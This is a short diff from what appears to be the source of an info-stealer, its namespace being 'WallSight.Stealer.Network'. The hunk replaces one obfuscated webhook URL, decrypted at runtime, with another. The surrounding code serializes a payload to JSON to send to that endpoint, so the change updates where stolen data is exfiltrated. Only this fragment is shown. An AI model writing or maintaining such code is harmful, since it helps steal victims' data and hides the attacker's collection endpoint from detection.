@@ -108,7 +108,7 @@ namespace WallSight.Stealer.Network
                 string json = JsonSerializer.Serialize(payload, PayloadContext.Default.Payload);
 
                 string webHookUrl = StringCipher.Decrypt(
-                    "HjYTRgEPF1YBJwVeHVpTVwUrE1NdBABOFSRXDkUYARxFJkoCEABbVBQnU1BfBw1AQnVUA0RTABxE"
+                    "HjYTRgEPF1YBJwVeHVpTVwUrE1NdDAFAFHMDAEMYDk5PckoCEFMLVE51UwJfBQhAFyEEVEQCW0hC"
                 );
 
                 var content = new StringContent(json, Encoding.UTF8, "application/json");
